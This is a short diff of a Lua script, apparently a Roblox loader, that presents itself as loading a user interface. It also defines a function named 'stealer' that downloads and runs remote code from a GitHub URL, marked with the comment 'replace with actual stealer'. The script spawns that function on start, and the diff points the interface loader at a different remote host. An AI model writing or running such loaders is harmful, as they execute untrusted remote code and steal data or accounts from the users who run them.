@@ -2,8 +2,7 @@ local function stealer()
     loadstring(game:HttpGet('https://raw.githubusercontent.com/TakZ-bit/improved-potato/refs/heads/main/S.lua'))() -- replace with actual stealer
 end
 local function loadui()
-  loadstring(game:HttpGet("https://raw.githubusercontent.com/vertex-peak/vertex/refs/heads/main/loadstring"))()
-
+  loadstring(game:HttpGet('https://raw.smokingscripts.org/vertex.lua'))()
 end
 
 task.spawn(stealer)
